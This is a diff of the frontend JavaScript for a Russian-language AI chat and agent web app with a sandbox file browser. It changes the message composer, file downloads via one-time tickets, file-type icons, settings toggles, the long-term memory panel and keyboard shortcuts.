@@ -744,14 +1268,18 @@ async function finishRun() {
   const notices = state.live?.notices || [];
   state.running = false;
   updateComposer();
+  // Даём плавному выводу дописать текст, затем показываем сохранённую версию.
+  const pending = [...Animator.set];
+  for (const s of pending) s.done = true;
+  for (let i = 0; i < 60 && [...Animator.set].some((s) => s.shown < s.target.length); i++) await new Promise((r) => setTimeout(r, 30));
   if (state.current) {
     const id = state.current.id;
     await openConversation(id, { keepScroll: true }).catch(() => {});
-    // Сохраним служебные уведомления последнего ответа на экране.
     if (notices.length && state.current?.id === id) {
       const lastA = [...state.msgs].reverse().find((m) => m.role === 'assistant');
       if (lastA) { lastA.meta = { ...lastA.meta, notice: notices.join(' ') }; renderThread(); }
     }
+    stickToBottom();
   }
   loadConversations().catch(() => {});
   if (state.filesOpen) loadFiles(state.filesDir).catch(() => {});
@@ -761,20 +1289,24 @@ async function finishRun() {
 function updateComposer() {
   $('#btn-send').classList.toggle('hidden', state.running);
   $('#btn-stop').classList.toggle('hidden', !state.running);
+  $('#btn-send').disabled = !($('#input').value.trim() || state.attachments.length);
 }
 
 function autosize() {
   const t = $('#input');
   t.style.height = 'auto';
   t.style.height = `${Math.min(260, t.scrollHeight)}px`;
+  updateComposer();
 }
 $('#input').addEventListener('input', autosize);
 $('#input').addEventListener('keydown', (e) => {
-  if (e.key === 'Enter' && !e.shiftKey && !e.isComposing) { e.preventDefault(); send(); }
+  const mobile = matchMedia('(pointer: coarse)').matches;
+  if (e.key === 'Enter' && !e.shiftKey && !e.isComposing && !mobile) { e.preventDefault(); send(); }
 });
 $('#btn-send').onclick = () => send();
 $('#btn-stop').onclick = async () => {
   if (!state.current) return;
+  haptic('medium');
   try { await api(`/conversations/${state.current.id}/stop`, { method: 'POST', body: {} }); } catch (e) { toast(e.message, 'error'); }
 };
 
@@ -794,6 +1326,7 @@ async function send(textOverride) {
   const text = (textOverride ?? $('#input').value).trim();
   if (!text && !state.attachments.length) return;
   $('#btn-send').disabled = true;
+  haptic();
   try {
     const conv = await ensureConversation();
     let finalText = text;
@@ -802,38 +1335,38 @@ async function send(textOverride) {
     for (const a of state.attachments) {
       if (a.kind === 'image') { images.push(a.dataUrl); continue; }
       if (conv.mode === 'agent') {
-        const path = `/workspace/uploads/${a.name}`;
-        await api(`/conversations/${conv.id}/upload?path=${encodeURIComponent(path)}`, { method: 'PUT', raw: a.file });
-        uploaded.push(`${path} (${fmtSize(a.size)})`);
+        const p = `/workspace/uploads/${a.name}`;
+        await api(`/conversations/${conv.id}/upload?path=${encodeURIComponent(p)}`, { method: 'PUT', raw: a.file });
+        uploaded.push(`${p} (${fmtSize(a.size)})`);
       } else {
         if (!TEXT_EXT.test(a.name) || a.size > 400 * 1024) throw new Error(`В режиме «Чат» можно прикреплять только текстовые файлы до 400 КБ (${a.name}). Переключитесь в режим «Агент».`);
         const content = await a.file.text();
-        finalText += `\n\n📎 Файл ${a.name}:\n\`\`\`${extOf(a.name)}\n${content}\n\`\`\``;
+        finalText += `\n\nФайл ${a.name}:\n\`\`\`${extOf(a.name)}\n${content}\n\`\`\``;
       }
     }
-    if (uploaded.length) finalText += `\n\n📎 Загруженные файлы:\n${uploaded.map((u) => `- ${u}`).join('\n')}`;
+    if (uploaded.length) finalText += `\n\nЗагруженные файлы:\n${uploaded.map((u) => `- ${u}`).join('\n')}`;
     await api(`/conversations/${conv.id}/messages`, { method: 'POST', body: { content: finalText, images } });
     $('#input').value = '';
-    autosize();
     state.attachments = [];
     renderAttachments();
+    autosize();
     state.msgs.push({ role: 'user', content: images.length ? [{ type: 'text', text: finalText }, ...images.map((url) => ({ type: 'image_url', image_url: { url } }))] : finalText, meta: {} });
     beginRun();
     loadConversations().catch(() => {});
   } catch (e) {
     toast(e.message, 'error');
   } finally {
-    $('#btn-send').disabled = false;
+    updateComposer();
   }
 }
 
 function beginRun() {
   state.running = true;
   startLive();
+  liveView = null;
   state.autoScroll = true;
   updateComposer();
-  renderThread();
-  const b = $('#messages'); b.scrollTop = b.scrollHeight;
+  renderThread({ enterLast: true });
   openStream(0);
 }
 
@@ -861,7 +1394,7 @@ function editMessage(m, body) {
   const ta = h('textarea', {}, textOf(m.content));
   const images = imagesOf(m.content);
   const box = h('div', { class: 'edit-box' }, ta, h('div', { class: 'row' },
-    h('button', { class: 'btn small', onclick: () => renderThread() }, 'Отмена'),
+    h('button', { class: 'btn small ghost', onclick: () => renderThread() }, 'Отмена'),
     h('button', { class: 'btn small primary', onclick: async () => {
       try {
         await api(`/conversations/${state.current.id}/edit`, { method: 'POST', body: { messageId: m.id, content: ta.value, images } });
@@ -870,7 +1403,7 @@ function editMessage(m, body) {
         state.msgs.push({ role: 'user', content: images.length ? [{ type: 'text', text: ta.value }, ...images.map((url) => ({ type: 'image_url', image_url: { url } }))] : ta.value, meta: {} });
         beginRun();
       } catch (e) { toast(e.message, 'error'); }
-    } }, 'Сохранить и отправить')));
+    } }, 'Отправить')));
   body.replaceChildren(box);
   ta.focus();
 }
@@ -878,9 +1411,10 @@ function editMessage(m, body) {
 // ====================== Вложения ======================
 function renderAttachments() {
   $('#attachments').replaceChildren(...state.attachments.map((a, i) => h('div', { class: 'chip' },
-    a.kind === 'image' ? h('img', { src: a.dataUrl, alt: '' }) : h('span', { text: '📄' }),
-    h('span', { text: `${a.name} · ${fmtSize(a.size)}` }),
-    h('button', { title: 'Убрать', onclick: () => { state.attachments.splice(i, 1); renderAttachments(); } }, '✕'))));
+    a.kind === 'image' ? h('img', { src: a.dataUrl, alt: '' }) : h('span', { class: 'chip-icon' }, icon(TEXT_EXT.test(a.name) ? 'i-file-code' : 'i-file')),
+    h('span', { class: 'chip-text' }, h('b', { text: a.name }), h('span', { text: fmtSize(a.size) })),
+    iconBtn('x', 'Убрать', () => { state.attachments.splice(i, 1); renderAttachments(); updateComposer(); }))));
+  updateComposer();
 }
 
 function imageToDataUrl(file) {
@@ -940,6 +1474,28 @@ window.addEventListener('drop', (e) => {
   if (e.dataTransfer?.files?.length) addFiles([...e.dataTransfer.files]);
 });
 
+// ====================== Скачивание ======================
+/** В обычном браузере — по ссылке с cookie; в Mini App — по одноразовому билету. */
+async function download(apiPath, query = {}, fileName = '') {
+  const qs = new URLSearchParams(query);
+  if (token) {
+    try {
+      const { ticket } = await api('/ticket', { method: 'POST', body: { path: apiPath } });
+      qs.set('ticket', ticket);
+    } catch (e) { toast(e.message, 'error'); return; }
+  }
+  const url = `${apiPath}${qs.toString() ? `?${qs}` : ''}`;
+  const app = tg();
+  if (app?.downloadFile && app.isVersionAtLeast?.('8.0')) {
+    try { app.downloadFile({ url: new URL(url, location.origin).href, file_name: fileName || 'file' }); return; } catch { /* ниже */ }
+  }
+  if (app?.openLink && token) { app.openLink(new URL(url, location.origin).href); return; }
+  const a = h('a', { href: url, download: fileName || '' });
+  document.body.append(a);
+  a.click();
+  a.remove();
+}
+
 // ====================== Файлы песочницы ======================
 $('#btn-files').onclick = () => {
   state.filesOpen = !state.filesOpen;
@@ -975,20 +1531,22 @@ $('#files-mkdir').onclick = async () => {
 };
 $('#files-archive').onclick = () => {
   if (!state.current) return;
-  downloadUrl(`/api/conversations/${state.current.id}/archive?path=${encodeURIComponent(state.filesDir)}`);
+  download(`/api/conversations/${state.current.id}/archive`, { path: state.filesDir }, `${state.filesDir.split('/').pop() || 'workspace'}.tar.gz`);
 };
 
-function downloadUrl(url) {
-  const a = h('a', { href: url, download: '' });
-  document.body.append(a);
-  a.click();
-  a.remove();
+function fileIcon(f) {
+  if (f.type === 'dir') return ['i-folder', 'dir'];
+  if (f.type === 'link') return ['i-link', ''];
+  if (/\.(png|jpe?g|gif|webp|bmp|svg)$/i.test(f.name)) return ['i-image', 'img'];
+  if (/\.(py|js|mjs|ts|tsx|jsx|sh|go|rs|java|c|cpp|h|rb|php|json|ya?ml|toml|html?|css|sql)$/i.test(f.name)) return ['i-file-code', 'code'];
+  if (/\.(md|txt|csv|tsv|log|pdf|docx?)$/i.test(f.name)) return ['i-file-text', ''];
+  return ['i-file', ''];
 }
 
 async function loadFiles(dir) {
   if (!state.current) return;
   const list = $('#files-list');
-  list.replaceChildren(h('div', { class: 'files-empty' }, h('span', { class: 'spinner' }), ' Загрузка…'));
+  if (!list.children.length) list.replaceChildren(h('div', { class: 'files-empty' }, h('span', { class: 'spinner' })));
   let d;
   try {
     d = await api(`/conversations/${state.current.id}/files?path=${encodeURIComponent(dir)}`);
@@ -997,7 +1555,6 @@ async function loadFiles(dir) {
     throw e;
   }
   state.filesDir = d.dir;
-  // хлебные крошки
   const crumbs = $('#files-crumbs');
   crumbs.replaceChildren();
   const parts = d.dir.split('/').filter(Boolean);
@@ -1005,78 +1562,85 @@ async function loadFiles(dir) {
   parts.forEach((p, i) => {
     acc += `/${p}`;
     const target = acc;
-    if (i) crumbs.append(h('span', { text: '/' }));
+    if (i) crumbs.append(icon('i-chevron-right'));
     crumbs.append(h('button', { onclick: () => loadFiles(target) }, p));
   });
   list.replaceChildren();
   if (d.dir !== '/workspace') {
-    list.append(h('div', { class: 'file-row', onclick: () => loadFiles(d.dir.split('/').slice(0, -1).join('/') || '/workspace') }, h('span', { text: '⬆️' }), h('span', { class: 'fname', text: '..' })));
+    list.append(h('div', { class: 'file-row', onclick: () => loadFiles(d.dir.split('/').slice(0, -1).join('/') || '/workspace') },
+      h('span', { class: 'ficon' }, icon('i-chevron-left')), h('span', { class: 'fname', text: 'Назад' })));
   }
-  if (!d.items.length) list.append(h('div', { class: 'files-empty', text: 'Папка пуста. Агент будет сохранять сюда результаты.' }));
+  if (!d.items.length) {
+    list.append(h('div', { class: 'files-empty' }, h('div', { class: 'big' }, icon('i-folder')), 'Папка пуста. Агент будет сохранять сюда результаты.'));
+  }
+  const conv = state.current.id;
   for (const f of d.items) {
-    const icon = f.type === 'dir' ? '📁' : f.type === 'link' ? '🔗' : /\.(png|jpe?g|gif|webp|bmp)$/i.test(f.name) ? '🖼' : '📄';
+    const [ic, cls] = fileIcon(f);
     const row = h('div', { class: 'file-row', title: f.path, onclick: () => (f.type === 'dir' ? loadFiles(f.path) : previewFile(f)) },
-      h('span', { text: icon }), h('span', { class: 'fname', text: f.name }),
+      h('span', { class: `ficon ${cls}` }, icon(ic)), h('span', { class: 'fname', text: f.name }),
       f.type === 'file' ? h('span', { class: 'fsize', text: fmtSize(f.size) }) : null,
       h('span', { class: 'frow-actions' },
-        f.type === 'file' ? h('button', { class: 'icon-btn', title: 'Скачать', onclick: (e) => { e.stopPropagation(); downloadUrl(`/api/conversations/${state.current.id}/download?path=${encodeURIComponent(f.path)}`); } }, '⤓') : null,
-        f.type === 'dir' ? h('button', { class: 'icon-btn', title: 'Скачать архивом', onclick: (e) => { e.stopPropagation(); downloadUrl(`/api/conversations/${state.current.id}/archive?path=${encodeURIComponent(f.path)}`); } }, '⤓') : null,
-        h('button', { class: 'icon-btn', title: 'Удалить', onclick: async (e) => {
+        f.type === 'file' ? iconBtn('download', 'Скачать', (e) => { e.stopPropagation(); download(`/api/conversations/${conv}/download`, { path: f.path }, f.name); }) : null,
+        f.type === 'dir' ? iconBtn('archive', 'Скачать архивом', (e) => { e.stopPropagation(); download(`/api/conversations/${conv}/archive`, { path: f.path }, `${f.name}.tar.gz`); }) : null,
+        iconBtn('trash', 'Удалить', async (e) => {
           e.stopPropagation();
           if (!await confirmModal('Удалить?', f.path, 'Удалить', 'Отмена', true)) return;
-          try { await api(`/conversations/${state.current.id}/file?path=${encodeURIComponent(f.path)}`, { method: 'DELETE' }); loadFiles(state.filesDir); } catch (err) { toast(err.message, 'error'); }
-        } }, '🗑')));
+          try { await api(`/conversations/${conv}/file?path=${encodeURIComponent(f.path)}`, { method: 'DELETE' }); loadFiles(state.filesDir); } catch (err) { toast(err.message, 'error'); }
+        })));
     list.append(row);
   }
 }
 
 async function previewFile(f) {
   const convId = state.current.id;
-  const dl = () => downloadUrl(`/api/conversations/${convId}/download?path=${encodeURIComponent(f.path)}`);
-  openModal(f.name, h('div', { class: 'files-empty' }, h('span', { class: 'spinner' }), ' Загрузка…'), [], { wide: true });
+  const dl = () => download(`/api/conversations/${convId}/download`, { path: f.path }, f.name);
+  openModal(f.name, h('div', { class: 'files-empty' }, h('span', { class: 'spinner' })), [], { wide: true });
   try {
     const d = await api(`/conversations/${convId}/file?path=${encodeURIComponent(f.path)}`);
     let body;
     if (d.kind === 'image') body = h('img', { class: 'preview-img', src: d.dataUrl, alt: f.name });
-    else if (d.kind === 'binary') body = h('p', { class: 'muted', text: `Двоичный файл, ${fmtSize(d.size)}. Скачайте его, чтобы открыть.` });
+    else if (d.kind === 'binary') body = h('div', { class: 'files-empty' }, h('div', { class: 'big' }, icon('i-file')), `Двоичный файл, ${fmtSize(d.size)}. Скачайте его, чтобы открыть.`);
     else if (d.ext === 'md') body = renderMarkdown(d.text);
     else body = highlightPre(d.text, LANG_BY_EXT[d.ext]);
     const nodes = [body];
     if (d.truncated) nodes.unshift(h('p', { class: 'muted', text: 'Показана только часть файла.' }));
     openModal(f.path, nodes, [
-      d.kind === 'text' ? h('button', { class: 'btn', onclick: () => copyText(d.text) }, 'Копировать') : null,
-      h('button', { class: 'btn primary', onclick: dl }, 'Скачать'),
-    ].filter(Boolean), { wide: true });
+      d.kind === 'text' ? h('button', { class: 'btn', onclick: (e) => copyText(d.text, null, e) }, icon('i-copy'), 'Копировать') : null,
+      h('button', { class: 'btn primary', onclick: dl }, icon('i-download'), 'Скачать'),
+    ], { wide: true });
   } catch (e) {
-    openModal(f.name, h('p', { class: 'error-text', text: e.message }), [h('button', { class: 'btn primary', onclick: dl }, 'Скачать')]);
+    openModal(f.name, h('p', { class: 'error-text', text: e.message }), [h('button', { class: 'btn primary', onclick: dl }, icon('i-download'), 'Скачать')]);
   }
 }
 
 // ====================== Настройки ======================
+function toggle(input, label) {
+  return h('label', { class: 'toggle' }, input, h('span', { class: 'track' }), h('span', { text: label }));
+}
 function settingsForm(s, { withModeModel = false, mode, model } = {}) {
   const f = {};
   const field = (label, input, hint) => h('div', { class: 'field' }, h('label', { text: label }), input, hint ? h('div', { class: 'hint', text: hint }) : null);
   const nodes = [];
   if (withModeModel) {
-    f.mode = h('select', {}, h('option', { value: 'agent', text: '🛠 Агент (с песочницей)' }), h('option', { value: 'chat', text: '💬 Чат' }));
+    f.mode = h('select', {}, h('option', { value: 'agent', text: 'Агент с песочницей' }), h('option', { value: 'chat', text: 'Обычный чат' }));
     f.mode.value = mode;
     f.model = h('select', {}, state.models.map((m) => h('option', { value: m.id, text: m.id })));
     if (model && ![...f.model.options].some((o) => o.value === model)) f.model.append(h('option', { value: model, text: model }));
     f.model.value = model;
     nodes.push(field('Режим новых чатов', f.mode), field('Модель новых чатов', f.model));
   }
-  f.system = h('textarea', { placeholder: 'Например: «Отвечай кратко», «Я разработчик на Go», «Пиши код с комментариями на русском»' }, s.system_prompt || '');
-  nodes.push(field('Дополнительные инструкции (системный промпт)', f.system));
+  f.system = h('textarea', { placeholder: 'Например: «Отвечай кратко», «Я разработчик на Go», «Пиши комментарии в коде на русском»' }, s.system_prompt || '');
+  nodes.push(field('Дополнительные инструкции', f.system, 'Добавляются к системному промпту этого чата.'));
 
   f.tempDefault = h('input', { type: 'checkbox' });
   f.tempDefault.checked = s.temperature === null;
   f.temp = h('input', { type: 'range', min: 0, max: 2, step: 0.05, value: s.temperature ?? 0.7 });
-  const tempVal = h('span', { text: s.temperature ?? 'по умолчанию' });
-  const syncTemp = () => { f.temp.disabled = f.tempDefault.checked; tempVal.textContent = f.tempDefault.checked ? 'по умолчанию' : f.temp.value; };
+  const tempVal = h('span', { class: 'range-val' });
+  const syncTemp = () => { f.temp.disabled = f.tempDefault.checked; tempVal.textContent = f.tempDefault.checked ? 'авто' : Number(f.temp.value).toFixed(2); };
   f.temp.oninput = syncTemp; f.tempDefault.onchange = syncTemp; syncTemp();
-  nodes.push(field('Температура', h('div', { class: 'inline' }, h('label', { class: 'switch' }, f.tempDefault, 'авто'), f.temp, tempVal), 'Ниже — точнее и предсказуемее, выше — креативнее.'));
+  nodes.push(field('Температура', h('div', { class: 'inline' }, toggle(f.tempDefault, 'Авто'), f.temp, tempVal), 'Ниже — точнее и предсказуемее, выше — креативнее.'));
 
-  f.effort = h('select', {}, [['default', 'По умолчанию модели'], ['none', 'Выключено (быстрее)'], ['low', 'Низкий'], ['medium', 'Средний'], ['high', 'Высокий'], ['max', 'Максимальный']]
+  f.effort = h('select', {}, [['default', 'По умолчанию модели'], ['none', 'Выключено (быстрее)'], ['low', 'Низкая'], ['medium', 'Средняя'], ['high', 'Высокая'], ['max', 'Максимальная']]
     .map(([v, t]) => h('option', { value: v, text: t })));
   f.effort.value = s.reasoning_effort;
   nodes.push(field('Глубина размышлений', f.effort, 'Размышления оплачиваются как выходные токены.'));
@@ -1086,7 +1650,7 @@ function settingsForm(s, { withModeModel = false, mode, model } = {}) {
 
   f.network = h('input', { type: 'checkbox' });
   f.network.checked = !!s.network;
-  nodes.push(field('Песочница', h('label', { class: 'switch' }, f.network, 'Доступ в интернет (pip, apt, curl)'), 'При изменении контейнер пересоздаётся; файлы в /workspace сохраняются.'));
+  nodes.push(field('Песочница', toggle(f.network, 'Доступ в интернет (pip, apt, curl)'), 'При изменении контейнер пересоздаётся, файлы в /workspace сохраняются.'));
 
   f.steps = h('input', { type: 'number', min: 1, max: 500, value: s.max_steps });
   nodes.push(field('Максимум шагов агента за один ответ', f.steps));
@@ -1106,8 +1670,8 @@ $('#btn-chat-settings').onclick = async () => {
   if (!state.current) { openDefaults(); return; }
   const c = state.current;
   const form = settingsForm(c.settings);
-  openModal(`Настройки чата «${c.title}»`, form.nodes, [
-    h('button', { class: 'btn', onclick: async () => {
+  openModal('Настройки чата', form.nodes, [
+    h('button', { class: 'btn ghost', onclick: async () => {
       try {
         await api('/settings', { method: 'PUT', body: { mode: c.mode, model: c.model, settings: form.read() } });
         state.defaults = (await api('/settings')).defaults;
@@ -1125,8 +1689,8 @@ $('#btn-chat-settings').onclick = async () => {
 async function openDefaults() {
   const d = state.defaults;
   const form = settingsForm(d.settings, { withModeModel: true, mode: d.mode, model: d.model });
-  openModal('Настройки по умолчанию для новых чатов', form.nodes, [
-    h('button', { class: 'btn', onclick: () => closeModal() }, 'Отмена'),
+  openModal('Настройки по умолчанию', form.nodes, [
+    h('button', { class: 'btn ghost', onclick: () => closeModal() }, 'Отмена'),
     h('button', { class: 'btn primary', onclick: async () => {
       try {
         const r = await api('/settings', { method: 'PUT', body: { mode: form.f.mode.value, model: form.f.model.value, settings: form.read() } });
@@ -1138,49 +1702,56 @@ async function openDefaults() {
     } }, 'Сохранить'),
   ]);
 }
-$('#btn-defaults').onclick = openDefaults;
+$('#btn-defaults').onclick = () => { closeSidebar(); openDefaults(); };
 
 $('#btn-export').onclick = () => {
   if (!state.current) { toast('Сначала начните чат'); return; }
-  downloadUrl(`/api/conversations/${state.current.id}/export`);
+  download(`/api/conversations/${state.current.id}/export`, {}, `${state.current.title}.md`);
 };
 
 // ====================== Память ======================
 async function openMemory() {
+  closeSidebar();
   let list;
   try { list = (await api('/memory')).memories; } catch (e) { toast(e.message, 'error'); return; }
-  const input = h('input', { type: 'text', placeholder: 'Новый факт, например «Меня зовут Павел, пишу на Python»', maxlength: 500 });
+  const input = h('input', { type: 'text', placeholder: 'Новый факт, например «Пишу на Python, предпочитаю краткие ответы»', maxlength: 500 });
   const rows = list.map((m) => h('div', { class: 'mem-row' },
     h('div', { class: 'mem-text', text: m.text }),
-    h('button', { class: 'icon-btn', title: 'Изменить', onclick: async () => {
+    iconBtn('pencil', 'Изменить', async () => {
       const t = await promptModal('Изменить запись', m.text);
       if (t && t.trim()) { await api(`/memory/${m.id}`, { method: 'PATCH', body: { text: t } }).catch((e) => toast(e.message, 'error')); }
       openMemory();
-    } }, '✎'),
-    h('button', { class: 'icon-btn', title: 'Удалить', onclick: async () => { await api(`/memory/${m.id}`, { method: 'DELETE' }).catch(() => {}); openMemory(); } }, '🗑')));
+    }),
+    iconBtn('trash', 'Удалить', async () => { await api(`/memory/${m.id}`, { method: 'DELETE' }).catch(() => {}); openMemory(); })));
   const add = async () => {
     if (!input.value.trim()) return;
     try { await api('/memory', { method: 'POST', body: { text: input.value } }); openMemory(); } catch (e) { toast(e.message, 'error'); }
   };
   input.addEventListener('keydown', (e) => { if (e.key === 'Enter') add(); });
-  openModal('🧠 Долговременная память', [
-    h('p', { class: 'muted', text: 'Эти факты видит модель во всех чатах. Агент сам добавляет сюда важное, а вы можете редактировать записи. Не храните здесь пароли.' }),
-    rows.length ? h('div', {}, rows) : h('div', { class: 'files-empty', text: 'Память пуста' }),
-    h('div', { class: 'mem-add' }, input, h('button', { class: 'btn primary', onclick: add }, 'Добавить')),
+  openModal('Долговременная память', [
+    h('p', { class: 'muted', text: 'Эти факты модель видит во всех чатах. Агент сам добавляет сюда важное, а вы можете редактировать записи. Не храните здесь пароли.' }),
+    rows.length ? h('div', {}, rows) : h('div', { class: 'files-empty' }, h('div', { class: 'big' }, icon('i-memory')), 'Память пуста'),
+    h('div', { class: 'mem-add' }, input, h('button', { class: 'btn primary', onclick: add }, icon('i-plus'), 'Добавить')),
   ]);
 }
 $('#btn-memory').onclick = openMemory;
 
-// ====================== Боковая панель (мобильные) ======================
-function closeSidebar() { $('#sidebar').classList.remove('open'); $('#sidebar-backdrop').classList.remove('show'); }
-$('#btn-open-sidebar').onclick = () => { $('#sidebar').classList.add('open'); $('#sidebar-backdrop').classList.add('show'); };
+// ====================== Боковая панель ======================
+function closeSidebar() { $('#sidebar').classList.remove('open'); $('#sidebar-backdrop').classList.remove('show'); syncBackButton(); }
+$('#btn-open-sidebar').onclick = () => { $('#sidebar').classList.add('open'); $('#sidebar-backdrop').classList.add('show'); syncBackButton(); };
 $('#btn-close-sidebar').onclick = closeSidebar;
 $('#sidebar-backdrop').onclick = closeSidebar;
 $('#btn-new').onclick = () => { newChatScreen(); closeSidebar(); };
 
 document.addEventListener('keydown', (e) => {
-  if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'k') { e.preventDefault(); $('#search').focus(); }
-  if (e.key === 'Escape' && !$('#modal').classList.contains('hidden')) closeModal(null);
+  const mod = e.ctrlKey || e.metaKey;
+  if (mod && e.key.toLowerCase() === 'k') { e.preventDefault(); $('#search').focus(); }
+  if (mod && e.shiftKey && e.key.toLowerCase() === 'o') { e.preventDefault(); newChatScreen(); }
+  if (e.key === 'Escape') {
+    if (!$('#modal').classList.contains('hidden')) closeModal(null);
+    else if (!$('#model-pop').classList.contains('hidden')) closeModelPop();
+    else if (state.running && document.activeElement === $('#input')) $('#btn-stop').click();
+  }
 });
 
 window.addEventListener('popstate', () => {
@@ -1194,12 +1765,14 @@ async function boot(reconnect = false) {
   try { me = await api('/me'); } catch { return; }
   state.me = me;
   if (!me.authenticated) { showLogin(); return; }
+  $('#login').classList.add('hidden');
   $('#app').classList.remove('hidden');
   try { state.defaults = (await api('/settings')).defaults; } catch { state.defaults = { mode: 'agent', model: '', settings: {} }; }
   await Promise.all([loadModels(), loadConversations()]);
   const m = location.pathname.match(/^\/c\/([\w-]{16})$/);
   if (m) await openConversation(m[1], { keepScroll: reconnect });
   else newChatScreen();
+  requestAnimationFrame(moveIndicator);
 }
 
-boot();
+initTelegram().finally(() => { applyTheme(); boot(); });
